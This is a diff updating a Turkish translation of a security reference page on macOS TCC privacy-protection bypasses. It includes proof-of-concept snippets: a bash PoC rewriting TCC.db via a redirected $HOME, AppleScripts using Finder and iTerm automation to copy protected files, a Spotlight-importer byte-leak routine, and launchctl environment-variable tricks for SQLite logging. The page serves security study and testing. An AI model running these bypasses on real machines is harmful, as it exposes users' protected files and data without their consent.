@@ -1,14 +1,14 @@
-# macOS TCC Bypass'ları
+# <span class="translation-source-anchor" id="macos-tcc-bypassları"></span><span class="translation-source-anchor" id="macos-tcc-bypasses"></span>macOS TCC Atlama Yöntemleri
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
-TCC izinlerinin depolanması ve Automation gönderen/hedef ilişkilendirmesi için [macOS TCC genel bakışına](../index.html#identify-apple-events-sender-and-target-grants) bakın.
+TCC izin depolaması ve Automation gönderen/hedef ilişkilendirmesi hakkında bilgi için [macOS TCC genel bakışına](../index.html#identify-apple-events-sender-and-target-grants) bakın.
 
-## İşlevselliğe göre
+## <span class="translation-source-anchor" id="by-functionality"></span>İşlevselliğe göre
 
-### Yazma Bypass'ı
+### <span class="translation-source-anchor" id="yazma-bypassı"></span><span class="translation-source-anchor" id="write-bypass"></span>Yazma Korumasını Atlatma
 
-Bu bir bypass değil, yalnızca TCC'nin çalışma şekli: **Yazmaya karşı koruma sağlamaz**. Terminal'in **bir kullanıcının Desktop'ını okuma izni olmasa bile oraya yazabilir**:
+Bu bir atlatma yöntemi değil, TCC'nin çalışma şeklidir: **Yazmaya karşı koruma sağlamaz**. Terminal'in **bir kullanıcının Masaüstünü okuma erişimi yoksa bile buraya yazabilir**:
 
 ```shell-session
 username@hostname ~ % ls Desktop
@@ -20,61 +20,62 @@ username@hostname ~ % cat Desktop/lalala
 asd
 ```
 
-The **extended attribute `com.apple.macl`**, yeni **file**'a eklenerek **creator app**'e dosyayı okuma erişimi verir.<sup>[[2]](#references)</sup>
+Yeni **dosyaya** , **oluşturan uygulamaya** dosyayı okuma erişimi vermek için **genişletilmiş `com.apple.macl` özniteliği** eklenir.<sup>[[2]](#references)</sup>
 
-### TCC ClickJacking
+### <span class="translation-source-anchor" id="tcc-clickjacking"></span>TCC Tıklama Tuzağı
 
-Kullanıcının fark etmeden **kabul etmesini** sağlamak için **TCC isteminin üzerine bir pencere yerleştirmek** mümkündür. PoC'yi [**TCC-ClickJacking**](https://github.com/breakpointHQ/TCC-ClickJacking)**.** adresinde bulabilirsiniz.<sup>[[18]](#references)</sup>
+Kullanıcının fark etmeden **kabul etmesini** sağlamak için **TCC isteminin üzerine bir pencere yerleştirmek** mümkündür. Bir PoC'yi [**TCC-ClickJacking**](https://github.com/breakpointHQ/TCC-ClickJacking). adresinde bulabilirsiniz.<sup>[[18]](#references)</sup>
 
 <figure><img src="broken-reference" alt=""><figcaption><p><a href="https://github.com/breakpointHQ/TCC-ClickJacking/raw/main/resources/clickjacking.jpg">https://github.com/breakpointHQ/TCC-ClickJacking/raw/main/resources/clickjacking.jpg</a></p></figcaption></figure>
 
-### Rastgele adla TCC isteği
+### <span class="translation-source-anchor" id="rastgele-adla-tcc-isteği"></span><span class="translation-source-anchor" id="tcc-request-by-arbitrary-name"></span>İstenilen adla TCC isteği
 
-Saldırgan, **`Info.plist` içinde herhangi bir adla** (ör. Finder, Google Chrome...) **uygulamalar oluşturabilir** ve bu uygulamalardan TCC korumalı bir konuma erişim istemelerini sağlayabilir. Kullanıcı, erişimi isteyenin meşru uygulama olduğunu düşünecektir.\
-Ayrıca, **meşru uygulamayı Dock'tan kaldırıp yerine sahte olanı koymak** mümkündür. Böylece kullanıcı sahte olana tıkladığında (aynı simgeyi kullanabilir) sahte uygulama meşru olanı çağırabilir, TCC izinlerini isteyebilir ve bir malware çalıştırarak kullanıcıya erişimi meşru uygulamanın istediğini düşündürebilir.<sup>[[2]](#references)</sup>
+Saldırgan, **`Info.plist`** içinde herhangi bir ada sahip uygulamalar **oluşturabilir** (ör. Finder, Google Chrome...) ve bu uygulamaların TCC korumalı bir konuma erişim istemesini sağlayabilir. Kullanıcı, erişimi isteyenin meşru uygulama olduğunu düşünecektir.\
+Ayrıca, **meşru uygulamayı Dock'tan kaldırıp yerine sahte olanı koymak** mümkündür, böylece kullanıcı sahte olana (aynı simgeyi kullanabilir) tıkladığında, bu sahte uygulama meşru uygulamayı çağırabilir, TCC izinleri isteyebilir ve kötü amaçlı yazılım çalıştırabilir; bu da kullanıcının erişimi meşru uygulamanın istediğine inanmasına yol açar.<sup>[[2]](#references)</sup>
 
 <figure><img src="https://lh7-us.googleusercontent.com/Sh-Z9qekS_fgIqnhPVSvBRmGpCXCpyuVuTw0x5DLAIxc2MZsSlzBOP7QFeGo_fjMeCJJBNh82f7RnewW1aWo8r--JEx9Pp29S17zdDmiyGgps1hH9AGR8v240m5jJM8k0hovp7lm8ZOrbzv-RC8NwzbB8w=s2048" alt="" width="375"><figcaption></figcaption></figure>
 
 Daha fazla bilgi ve PoC:
 
+
 {{#ref}}
 ../../../macos-privilege-escalation.md
 {{#endref}}
 
-### SSH Bypass
+### <span class="translation-source-anchor" id="ssh-bypass"></span>SSH Atlatması
 
-Varsayılan olarak **SSH üzerinden erişim "Full Disk Access"e sahipti**. Bunu devre dışı bırakmak için SSH'nin listede yer alması ancak devre dışı bırakılmış olması gerekir (listeden kaldırmak bu ayrıcalıkları kaldırmaz):<sup>[[2]](#references)</sup>
+Varsayılan olarak **SSH üzerinden erişim "Tam Disk Erişimi"ne sahipti**. Bunu devre dışı bırakmak için listede bulunması ancak devre dışı bırakılmış olması gerekir (listeden kaldırmak bu ayrıcalıkları kaldırmaz):<sup>[[2]](#references)</sup>
 
-![TCC Request by arbitrary name - SSH Bypass: By default an access via SSH used to have "Full Disk Access" . In order to disable this you need to have it listed but disabled (removing it...](<../../../../../images/image (1077).png>)
+![İstenilen adla TCC isteği - SSH Atlatması: Varsayılan olarak SSH üzerinden erişim "Tam Disk Erişimi"ne sahipti. Bunu devre dışı bırakmak için listede bulunması ancak devre dışı bırakılmış olması gerekir (listeden kaldırmak...](<../../../../../images/image (1077).png>)
 
-Bazı **malware'lerin bu korumayı nasıl aşabildiğine** dair örnekleri burada bulabilirsiniz:
+Burada bazı **kötü amaçlı yazılımların bu korumayı nasıl atlatabildiğine** dair örnekler bulabilirsiniz:
 
 - [https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/](https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/) <sup>[[9]](#references)</sup>
 
 > [!CAUTION]
-> SSH'yi etkinleştirebilmek için artık **Full Disk Access** gerektiğini unutmayın.
+> SSH'yi etkinleştirmek için artık **Tam Disk Erişimi** gerektiğini unutmayın.
 
-### Uzantıları işleme - CVE-2022-26767
+### <span class="translation-source-anchor" id="handle-extensions---cve-2022-26767"></span>Uzantıları işleme - CVE-2022-26767
 
-**`com.apple.macl`** özniteliği, **belirli bir uygulamaya dosyayı okuma izni vermek** için dosyalara eklenir. Bu öznitelik, bir dosya uygulamanın üzerine **sürüklenip bırakıldığında** veya kullanıcı bir dosyayı **varsayılan uygulamayla** açmak için **çift tıkladığında** ayarlanır.
+Dosyalara, **belirli bir uygulamaya dosyayı okuma izni** vermek için **`com.apple.macl`** özniteliği eklenir. Bu öznitelik, bir dosya uygulamanın üzerine **sürüklenip\&bırakıldığında** ayarlanır, veya kullanıcı bir dosyayı **varsayılan uygulamayla** açmak için dosyaya **çift tıkladığında**.
 
-Dolayısıyla bir kullanıcı, tüm uzantıları işlemek için **kötü amaçlı bir uygulama kaydedebilir** ve Launch Services'i çağırarak herhangi bir dosyayı **açabilir** (böylece kötü amaçlı dosyaya dosyayı okuma erişimi verilir).<sup>[[23]](#references)</sup>
+Bu nedenle kullanıcı, tüm uzantıları işlemek üzere **kötü amaçlı bir uygulama kaydedebilir** ve Launch Services'i çağırarak herhangi bir dosyayı **açabilir** (böylece kötü amaçlı dosyaya dosyayı okuma izni verilir).<sup>[[23]](#references)</sup>
 
 ### iCloud
 
-**`com.apple.private.icloud-account-access`** entitlement'ı sayesinde, **iCloud token'ları sağlayan** **`com.apple.iCloudHelper`** XPC service'iyle iletişim kurmak mümkündür.
+**`com.apple.private.icloud-account-access`** yetkisi sayesinde **`com.apple.iCloudHelper`** XPC hizmetiyle iletişim kurmak ve **iCloud belirteçlerini almak** mümkün.
 
-**iMovie** ve **Garageband** bu entitlement'a ve izin veren başka entitlement'lara sahipti.
+**iMovie** ve **Garageband** bu yetkiye ve buna olanak tanıyan başka yetkilere sahipti.
 
-Bu entitlement üzerinden **iCloud token'larını alma** exploit'i hakkında daha fazla **bilgi** için şu konuşmaya bakın: [**#OBTS v5.0: "What Happens on your Mac, Stays on Apple's iCloud?!" - Wojciech Regula**](https://www.youtube.com/watch?v=_6e2LhmxVc0)<sup>[[10]](#references)</sup>
+Bu yetkiyle **iCloud belirteçlerini alma** açığından yararlanma hakkında daha fazla **bilgi** için şu konuşmaya bakın: [**#OBTS v5.0: "Mac'inizde Olan Mac'inizde Kalır, Peki Apple'ın iCloud'unda Ne Olur?!" - Wojciech Regula**](https://www.youtube.com/watch?v=_6e2LhmxVc0)<sup>[[10]](#references)</sup>
 
-### Darwin notification adları üzerinden Spotlight importer leakage
+### <span class="translation-source-anchor" id="darwin-notification-adları-üzerinden-spotlight-importer-leakage"></span><span class="translation-source-anchor" id="spotlight-importer-leakage-via-darwin-notification-names"></span>Darwin bildirim adları üzerinden Spotlight içe aktarıcısında veri sızıntısı
 
-Bir Spotlight importer, Full Disk Access'i olmayan normal bir process dosyayı okuyamasa bile Spotlight'ın `GetMetadataForFile` callback'ine ilettiği dosyayı okuyabilir. [TCC yetkili bir process'e code injection](../macos-tcc-credential-and-data-theft.md) yönteminden farklı olarak bu yöntem, bir importer yükleyebilen ve eşleşen bir Spotlight indexing event'ini tetikleyebilen yerel bir foothold gerektirir. Importer sandbox içindedir; ancak yalnızca ad içeren Darwin notification'lar, bu sandbox'ın dışındaki bir listener'a byte'lar taşıyabilir. Bu, importer'dan root erişimine veya rastgele dosyalara erişime giden bir yol değil, bir data-leak channel'ıdır.<sup>[[24]](#references)</sup>
+Bir Spotlight içe aktarıcısı, normal bir süreç Tam Disk Erişimi olmadan dosyayı okuyamasa bile Spotlight'ın `GetMetadataForFile` geri çağrısına ilettiği dosyayı okuyabilir. [TCC tarafından yetkilendirilmiş bir sürece kod enjekte etmenin](../macos-tcc-credential-and-data-theft.md) aksine, bu yöntem için içe aktarıcı yükleyebilen ve uygun bir Spotlight dizinleme olayını tetikleyebilen yerel erişim gerekir. İçe aktarıcı korumalı alandadır; ancak yalnızca ad taşıyan Darwin bildirimleri, bu korumalı alanın dışındaki bir dinleyiciye bayt aktarabilir. Bu bir veri sızıntısı kanalıdır; içe aktarıcıdan root yetkisine veya rastgele dosyalara erişim yolu değildir.<sup>[[24]](#references)</sup>
 
-Hedef dosya türünü importer's `Info.plist` dosyasında `CFBundleDocumentTypes` → `LSItemContentTypes` altında tanımlayın, ardından bundle'ı `~/Library/Spotlight/` veya bir uygulamanın `Contents/Library/Spotlight/` dizinine yükleyin. Kaydı `mdimport -L` ile kontrol edin. [Spotlight importer bölümü](../../../../macos-auto-start-locations.md#spotlight-plugins), bundle'ın konumlandırılması ve dosya türü eşleştirmesini açıklar. Importer yalnızca Spotlight'ın kendisini seçtiği dosyaları alır; genellikle mevcut bir importer önceliklidir. macOS 26 Tahoe'da, bildirilen testlerde `mdimport -i` komutu anında özyinelemeli indexing işlemini güvenilir biçimde zorlamadı; `mdimport -r ~/Library/Spotlight/Spotlight.mdimporter` ise bu importer'ın sahip olduğunu belirttiği UTI'ların yeniden import edilmesini istedi.<sup>[[24]](#references)</sup>
+Hedef dosya türünü içe aktarıcının `Info.plist` dosyasındaki `CFBundleDocumentTypes` → `LSItemContentTypes` altında bildirin, ardından paketi `~/Library/Spotlight/` dizinine ya da bir uygulamanın `Contents/Library/Spotlight/` dizinine yükleyin. Kaydı `mdimport -L` ile kontrol edin. [Spotlight içe aktarıcıları bölümü](../../../../macos-auto-start-locations.md#spotlight-plugins), paket konumlandırma ve dosya türü eşleştirme konularını ele alır. İçe aktarıcı yalnızca Spotlight'ın kendisini seçtiği dosyaları alır; genellikle mevcut bir içe aktarıcı önceliklidir. macOS 26 Tahoe'da bildirilen testlerde `mdimport -i` komutu, özyinelemeli dizinlemeyi hemen ve güvenilir biçimde zorlamadı; `mdimport -r ~/Library/Spotlight/Spotlight.mdimporter` ise bu içe aktarıcının bildirdiği UTI'lerin yeniden içe aktarılmasını istedi.<sup>[[24]](#references)</sup>
 
-Bir channel testi için sandbox dışındaki bir listener'ı `notifyutil -w TEST_TEST_TEST` ile başlatın; ardından `CFNotificationCenterGetDarwinNotifyCenter()` ile `NULL` object ve `userInfo` kullanarak bir notification gönderin. `userInfo` payload'ı taşıyan distributed notification'ın aksine, Darwin notification yalnızca adını taşır. Binary data için `notify_register_dispatch` kullanarak dış listener'ı `0` ile `255` arasındaki ondalık adlara kaydedin; her callback'in kaydını karşılık gelen byte değerine eşleyin. `GetMetadataForFile` içinde yalnızca Spotlight'ın sağladığı `pathToFile` dosyasını okuyun ve her byte'ı ondalık bir notification adı olarak gönderin:<sup>[[24]](#references)</sup>
+Kanalı sınamak için korumalı alanın dışında `notifyutil -w TEST_TEST_TEST` komutuyla bir dinleyici başlatın; ardından `CFNotificationCenterGetDarwinNotifyCenter()` ile `NULL` nesnesi ve `userInfo` kullanarak bildirim gönderin. `userInfo` yükü taşıyan dağıtılmış bir bildirimin aksine, Darwin bildirimi yalnızca adını taşır. İkili veriler için harici dinleyiciyi `notify_register_dispatch` kullanarak `0` ile `255` arasındaki ondalık adlara kaydedin; her geri çağrının kaydını karşılık gelen bayt değeriyle eşleyin. `GetMetadataForFile` içinde yalnızca Spotlight'ın sağladığı `pathToFile` yolunu okuyun ve her baytı ondalık bir bildirim adı olarak gönderin:<sup>[[24]](#references)</sup>
 
 ```objectivec
 NSData *data = readBytes(pathToFile); // helper reading Spotlight's selected file
@@ -88,26 +89,26 @@ for (NSUInteger i = 0; i < data.length; i++) {
 }
 ```
 
-Dinleyici, TCC korumalı dosyanın kendisini okumak yerine bayt dizisini yeniden oluşturur. Yayımlanan PoC, SIP etkinken macOS 26'da FDA izni olmayan bir terminalden `knowledgeC.db` dosyasının ilk 64 baytını kurtardı. Bu yöntem düşük bant genişliklidir ve toplu kopyalama için güvenilir değildir: Spotlight hedef dosyayı dizine eklemeyebilir veya yeniden dizine eklemeyebilir; eşzamanlı importer örnekleri bildirim akışlarını iç içe geçirebilir. Sandbox sınırı mekanizmaları hakkında daha fazla bilgi için [macOS Sandbox Debug & Bypass](../../macos-sandbox/macos-sandbox-debug-and-bypass/) bölümüne bakın.<sup>[[24]](#references)</sup>
+Dinleyici, TCC tarafından korunan dosyayı kendisi okumak yerine bayt dizisini yeniden oluşturur. Yayımlanan PoC, macOS 26'da SIP etkin durumdayken, Tam Disk Erişimi olmayan bir terminalden `knowledgeC.db` dosyasının ilk 64 baytını kurtardı. Bu düşük bant genişlikli bir yöntemdir ve toplu kopyalama için güvenilir değildir: Spotlight hedef dosyayı dizine eklemeyebilir veya yeniden dizine eklemeyebilir; eşzamanlı içe aktarıcı örnekleri de bildirim akışlarını birbirine karıştırabilir. Diğer korumalı alan sınırı mekanizmaları için [macOS Korumalı Alanında Hata Ayıklama ve Aşma](../../macos-sandbox/macos-sandbox-debug-and-bypass/) sayfasına bakın.<sup>[[24]](#references)</sup>
 
-### kTCCServiceAppleEvents / Automation
+### <span class="translation-source-anchor" id="ktccserviceappleevents--automation"></span>kTCCServiceAppleEvents / Otomasyon
 
-**`kTCCServiceAppleEvents`** iznine sahip bir uygulama **diğer uygulamaları kontrol edebilir**. Bu, **diğer uygulamalara verilen izinleri kötüye kullanabileceği** anlamına gelir.<sup>[[2]](#references)</sup>
+**`kTCCServiceAppleEvents`** iznine sahip bir uygulama **diğer uygulamaları denetleyebilir**. Bu, **diğer uygulamalara verilmiş izinleri kötüye kullanabileceği** anlamına gelir.<sup>[[2]](#references)</sup>
 
-Apple Scripts hakkında daha fazla bilgi için:
+Apple Script'ler hakkında daha fazla bilgi için şuraya bakın:
 
 
 {{#ref}}
 macos-apple-scripts.md
 {{#endref}}
 
-Örneğin, bir uygulamanın **`iTerm` üzerinde Automation izni** varsa, bu örnekte **`Terminal` iTerm'e erişebilir**:
+Örneğin, bir uygulamanın **`iTerm` üzerinde Otomasyon izni** varsa; bu örnekte **`Terminal`** , iTerm'e erişebilir:
 
 <figure><img src="../../../../../images/image (981).png" alt=""><figcaption></figcaption></figure>
 
-#### iTerm üzerinden
+#### <span class="translation-source-anchor" id="over-iterm"></span>iTerm üzerinden
 
-FDA izni olmayan Terminal, bu izne sahip iTerm'i çağırıp işlemler gerçekleştirmek için kullanabilir:
+FDA'ya sahip olmayan Terminal, ona sahip olan iTerm'i çağırıp eylemleri gerçekleştirmek için kullanabilir:
 
 ```applescript:iterm.script
 tell application "iTerm"
@@ -125,9 +126,9 @@ end tell
 osascript iterm.script
 ```
 
-#### Finder Üzerinden
+#### <span class="translation-source-anchor" id="over-finder"></span>Finder üzerinden
 
-Veya bir uygulamanın Finder üzerinden erişimi varsa, bunun gibi bir script çalıştırabilir:
+Ya da Finder üzerinden erişimi olan bir uygulama, bunun gibi bir betik çalıştırabilir:
 
 ```applescript
 set a_user to do shell script "logname"
@@ -139,14 +140,14 @@ end tell
 do shell script "rm " & POSIX path of (copyFile as alias)
 ```
 
-## Uygulamaya göre davranış
+## <span class="translation-source-anchor" id="uygulamaya-göre-davranış"></span><span class="translation-source-anchor" id="by-app-behaviour"></span>Uygulama davranışıyla
 
 ### CVE-2020–9934 - TCC <a href="#c19b" id="c19b"></a>
 
-Kullanıcı alanındaki **tccd daemon**, TCC kullanıcı veritabanına şu konumdan erişmek için **`HOME`** **env** değişkenini kullanıyordu: **`$HOME/Library/Application Support/com.apple.TCC/TCC.db`**
+Kullanıcı alanındaki **tccd arka plan programı** , TCC kullanıcı veritabanına şu konumdan erişmek için **`HOME`** **ortam** değişkenini kullanıyordu: **`$HOME/Library/Application Support/com.apple.TCC/TCC.db`**
 
-[Bu Stack Exchange gönderisine](https://stackoverflow.com/questions/135688/setting-environment-variables-on-os-x/3756686#3756686) göre ve TCC daemon'ı mevcut kullanıcının etki alanında `launchd` aracılığıyla çalıştığı için, kendisine aktarılan **tüm ortam değişkenlerini kontrol etmek** mümkündür.<sup>[[19]](#references)</sup>\
-Böylece bir **saldırgan**, **`launchctl`** içinde **`$HOME` ortam** değişkenini **kontrol ettiği** bir **dizini** gösterecek şekilde ayarlayabilir, **TCC** daemon'ını **yeniden başlatabilir** ve son kullanıcıdan hiçbir zaman izin istemeden **TCC veritabanını doğrudan değiştirerek** kendisine **kullanılabilir tüm TCC yetkilerini** verebilir.<sup>[[1]](#references)</sup>\
+[Bu Stack Exchange gönderisine](https://stackoverflow.com/questions/135688/setting-environment-variables-on-os-x/3756686#3756686) göre ve TCC arka plan programı mevcut kullanıcının etki alanında `launchd` aracılığıyla çalıştığından, Kendisine aktarılan **tüm ortam değişkenlerini denetlemek** mümkündür.<sup>[[19]](#references)</sup>\
+Böylece bir **saldırgan, `$HOME` ortam** değişkenini, bir **denetimi altındaki** **dizine** işaret edecek şekilde **`launchctl`** içinde ayarlayabilir, **TCC** arka plan sürecini **yeniden başlatabilir** ve ardından **TCC veritabanını doğrudan değiştirebilir** ; böylece son kullanıcıya hiç sormadan kendisine **kullanılabilir tüm TCC yetkilerini** verebilir.<sup>[[1]](#references)</sup>\
 PoC:
 
 ```bash
@@ -176,125 +177,125 @@ X'fade0c000000003000000001000000060000000200000012636f6d2e6170706c652e5465726d69
 $> ls ~/Documents
 ```
 
-### CVE-2021-30761 - Notes
+### <span class="translation-source-anchor" id="cve-2021-30761---notes"></span>CVE-2021-30761 - Notlar
 
-Notes, TCC tarafından korunan konumlara erişebiliyordu ancak yeni oluşturulan bir not **korunmayan bir konumda saklanıyordu**. Bu nedenle saldırgan, Notes'tan korunan bir dosyayı nota kopyalamasını isteyebilir ve ardından ortaya çıkan verilere korunmayan konumdan erişebilirdi:
+Notlar'ın TCC tarafından korunan konumlara erişimi vardı, ancak yeni oluşturulan bir not **korumasız bir konumda saklanıyordu**. Bu nedenle saldırgan, Notlar'dan korumalı bir dosyayı nota kopyalamasını isteyebilir ve ardından korumasız konumdaki sonuç veriye erişebilirdi:
 
 <figure><img src="../../../../../images/image (476).png" alt=""><figcaption></figcaption></figure>
 
 ### CVE-2021-30782 - Translocation
 
-`libsecurity_translocate` kütüphanesini kullanan `/usr/libexec/lsd` binary'si, **nullfs** mount oluşturmasına izin veren `com.apple.private.nullfs_allow` entitlement'ına ve her dosyaya erişmek için **`kTCCServiceSystemPolicyAllFiles`** içeren `com.apple.private.tcc.allow` entitlement'ına sahipti.
+`libsecurity_translocate` kitaplığını kullanan `/usr/libexec/lsd` ikilisi, **nullfs** bağlama noktası oluşturmasına olanak tanıyan `com.apple.private.nullfs_allow` yetkisine ve `com.apple.private.tcc.allow` yetkisine sahipti Tüm dosyalara erişmek için **`kTCCServiceSystemPolicyAllFiles`** ile.
 
-"Library" öğesine quarantine attribute eklemek, **`com.apple.security.translocation`** XPC service'ini çağırmak ve böylece Library'yi **`$TMPDIR/AppTranslocation/d/d/Library`** konumuna eşlemek mümkündü; bu konumda Library içindeki tüm belgelere **erişilebilirdi**.
+"Library" dizinine karantina özniteliği eklemek, **`com.apple.security.translocation`** XPC hizmetini çağırmak ve böylece Library dizininin **`$TMPDIR/AppTranslocation/d/d/Library`** konumuna eşlenmesini sağlamak mümkündü; bu konumda Library içindeki tüm belgelere **erişilebiliyordu**.
 
-### CVE-2024-44131 - FileProvider symlink race
+### <span class="translation-source-anchor" id="cve-2024-44131---fileprovider-symlink-race"></span>CVE-2024-44131 - FileProvider sembolik bağlantı yarışı
 
-Dosya işlemlerini **privileged helper**'a (burada **`fileproviderd`** / `Files.app`) devreden uygulamalar, öğeleri **kullanıcı adına** kopyalar veya taşır; dolayısıyla kopyalama, çağıranın değil helper'ın yetkileriyle çalışır.
+Dosya işlemlerini **ayrıcalıklı bir yardımcı sürece** (burada **`fileproviderd`** / `Files.app`) devreden uygulamalar, öğeleri **kullanıcı adına** kopyalar veya taşır; dolayısıyla kopyalama, çağıranın değil yardımcının ayrıcalıklarıyla yürütülür.
 
-Jamf Threat Labs, işlemden önce yapılan symlink doğrulamasının **race edilebildiğini** gösterdi: saldırgan symlink'i (kontrol edilen) yolun **son** bileşenine yerleştirmek yerine, kopyalama başladıktan **sonra** yolun bir **ara** dizinini değiştirir. Ardından privileged helper, saldırganın kontrolündeki bağlantıyı izler ve hiçbir zaman bir prompt göstermeden TCC tarafından korunan konumları okur/yazar.<sup>[[5]](#references)</sup>
+Jamf Threat Labs, işlemden önce yapılan sembolik bağlantı doğrulamasının **yarış durumuna sokulabileceğini** gösterdi: saldırgan, (denetlenen) yolun **son** bileşenine sembolik bağlantı yerleştirmek yerine, saldırgan, yolun **ara** dizinlerinden birini **kopyalama başladıktan sonra** değiştirir. Ayrıcalıklı yardımcı süreç daha sonra saldırganın denetimindeki bağlantıyı izleyerek **hiçbir uyarı göstermeden** TCC tarafından korunan konumları okur/yazar.<sup>[[5]](#references)</sup>
 
-Yollarında rastgele UUID ile korunmayan dizinler (örneğin `~/Library/Mobile Documents/com~apple~CloudDocs`) en kolay hedeflerdir; çünkü saldırgan race için gereken tam yolu tahmin edebilir.
+Yolunda rastgele bir UUID ile **korunmayan** dizinler (örneğin `~/Library/Mobile Documents/com~apple~CloudDocs`), saldırgan tam yolu tahmin edip yarışı tetikleyebildiğinden en kolay hedeflerdir.
 
 > [!TIP]
-> Aranması gereken genel örüntü şudur: **bir yolu birden fazla kez çözen her privileged process** (check-then-use veya kaynak ve hedefi ayrı ayrı çözen `rename()`/`copyfile()`) yolun ortasındaki bir dizin değiştirilerek race edilebilir. Bu açığı yalnızca `O_NOFOLLOW_ANY`, önceden açılmış bir dizin FD'si üzerinde `openat()` veya `realpath()` + yeniden doğrulama gerçekten kapatır.
+> Aranması gereken genel örüntü şudur: **bir yolu birden fazla kez çözen her ayrıcalıklı süreç** (önce denetle, sonra kullan yaklaşımı veya kaynakla hedefi ayrı ayrı çözen `rename()`/`copyfile()`), yolun ortasındaki bir dizin değiştirilerek yarış durumuna sokulabilir. Bu açığı gerçekten kapatanlar yalnızca `O_NOFOLLOW_ANY`, zaten açılmış bir dizin FD'si üzerinde `openat()` kullanılması veya `realpath()` + yeniden doğrulamadır.
 
-Daha fazla bilgi için [**Jamf Threat Labs yazısı**](https://www.jamf.com/blog/tcc-bypass-steals-data-from-icloud/).<sup>[[5]](#references)</sup>
+Daha fazla bilgi için [**Jamf Threat Labs yazısına**](https://www.jamf.com/blog/tcc-bypass-steals-data-from-icloud/) bakın.<sup>[[5]](#references)</sup>
 
 ### SQLITE_SQLLOG_DIR
 
-`libsqlite3`, environment variable'ları tarafından yönlendirilen bir logging hook'u ekleyen `SQLITE_ENABLE_SQLLOG` ile derlenebilir ([upstream `test_sqllog.c`](https://github.com/sqlite/sqlite/blob/master/src/test_sqllog.c)):<sup>[[6]](#references)</sup>
+`libsqlite3`, ortam değişkenleriyle çalışan bir günlükleme kancası ekleyen `SQLITE_ENABLE_SQLLOG` seçeneğiyle derlenebilir ([upstream `test_sqllog.c`](https://github.com/sqlite/sqlite/blob/master/src/test_sqllog.c)):<sup>[[6]](#references)</sup>
 
-- **`SQLITE_SQLLOG_DIR=path`** – **açılan her database için**, database dosyasının bir **kopyası** ve SQL ifadelerinin bir log'u `path` içine yazılır (dizinin önceden mevcut olması gerekir).
-- **`SQLITE_SQLLOG_REUSE_FILES=0`** – yeniden kullanmak yerine bir DB her açıldığında/eklendiğinde **yeni bir kopya** oluşturur.
-- **`SQLITE_SQLLOG_CONDITIONAL`** – yalnızca ana DB'nin yanında `<database>-sqllog` dosyası varsa bağlantıyı log'lar.
+- **`SQLITE_SQLLOG_DIR=path`** – **açılan her veritabanı** için, **veritabanı dosyasının bir kopyası** ve SQL ifadelerinin günlüğü `path` konumuna yazılır (dizin önceden mevcut olmalıdır).
+- **`SQLITE_SQLLOG_REUSE_FILES=0`** – DB her açıldığında/eklendiğinde mevcut kopyayı yeniden kullanmak yerine **yeni bir kopya oluşturur** .
+- **`SQLITE_SQLLOG_CONDITIONAL`** – yalnızca ana DB'nin yanında bir `<database>-sqllog` dosya varsa bağlantıyı günlüğe kaydeder.
 
-Bu variable'ı **FDA** yetkisine sahip ve SQLite database'leri açan bir process'e enjekte edebilirseniz, korunan database'leri kontrolünüzdeki bir dizine **kopyalar**. Hedef dosya adı saldırganın kontrolündeki verilerden türetildiği için, hedefte önceden oluşturulmuş bir **symlink** aynı yöntemi hedef process'in yetkileriyle **keyfi dosya yazma** işlemine dönüştürür.
+Bu değişkeni **FDA** yetkisine sahip ve SQLite veritabanlarını açan bir sürece aktarabilirseniz, korumalı veritabanlarını denetiminizdeki bir dizine **memnuniyetle kopyalar** . Hedef dosya adı saldırganın denetimindeki verilerden türetildiğinden, **hedef konuma yerleştirilmiş bir sembolik bağlantı** , aynı ilkel işlemi hedef sürecin ayrıcalıklarıyla **keyfî dosya yazma** işlemine dönüştürür.
 
-### **SQLITE_AUTO_TRACE**
+### <span class="translation-source-anchor" id="sqlite_auto_trace"></span>**SQLite otomatik izleme**
 
-**`SQLITE_AUTO_TRACE`** environment variable'ı ayarlanırsa **`libsqlite3.dylib`** kütüphanesi tüm SQL sorgularını **log'lamaya** başlar. Birçok uygulama bu kütüphaneyi kullandığından tüm SQLite sorgularını log'lamak mümkündü.<sup>[[22]](#references)</sup>
+Ortam değişkeni **`SQLITE_AUTO_TRACE`** ayarlanırsa, **`libsqlite3.dylib`** kitaplığı tüm SQL sorgularını **günlüğe kaydetmeye** başlar. Bu kitaplığı birçok uygulama kullandığından, tüm SQLite sorgularını günlüğe kaydetmek mümkündü.<sup>[[22]](#references)</sup>
 
-Apple'ın çeşitli uygulamaları, TCC tarafından korunan bilgilere erişmek için bu kütüphaneyi kullanıyordu.
+Bazı Apple uygulamaları, TCC tarafından korunan bilgilere erişmek için bu kitaplığı kullanıyordu.
 
 ```bash
 # Set this env variable everywhere
 launchctl setenv SQLITE_AUTO_TRACE 1
 ```
 
-### env-var ile yönlendirilen dosya yazma işlemlerini araştırma
+### <span class="translation-source-anchor" id="env-var-ile-yönlendirilen-dosya-yazma-işlemlerini-araştırma"></span><span class="translation-source-anchor" id="hunting-for-env-var-driven-file-writes"></span>Ortam değişkenlerinin yönlendirdiği dosya yazma işlemlerini araştırma
 
-Önceki iki örnek aynı genel tekniğin örnekleridir ve benzerlerini araştırmaya değer: **TCC ayrıcalıklarına sahip uygulamalara yüklenen framework'ler, çoğu zaman sürecin çağıranın kontrol ettiği bir yolda dosya oluşturmasını sağlayan debug/logging environment variable'ları sunar**.
+Önceki iki örnek aynı genel tekniğin örnekleridir ve benzerlerini araştırmaya değer: **TCC ayrıcalıklı uygulamalara yüklenen çerçeveler genellikle hata ayıklama/günlükleme ortam değişkenlerini açığa çıkarır; bunlar sürecin çağıranın belirlediği bir yola dosya oluşturmasını sağlar**.
 
-Bunları bulmak için izlenecek yol:
+Bulma iş akışı:
 
-1. FDA veya başka cazip bir TCC iznine sahip bir hedef seçin (`Music`, `TV`, `Terminal`, MDM agent'ları...) ve bağlandığı framework'leri listeleyin (`otool -L`, `vmmap`).
-2. Bu framework'lerde `getenv` dizelerini grep ile arayın: `strings -a /System/Library/Frameworks/<X>.framework/<X> | grep -iE '^[A-Z0-9_]{6,}$'`.
-3. Aday değişkenleri `launchctl setenv NAME /path/you/control` ile ayarlayın, uygulamayı başlatın ve dosya sistemindeki davranışını `fs_usage -w -f filesys <pid>` veya `sudo fs_usage | grep <path>` ile izleyin.
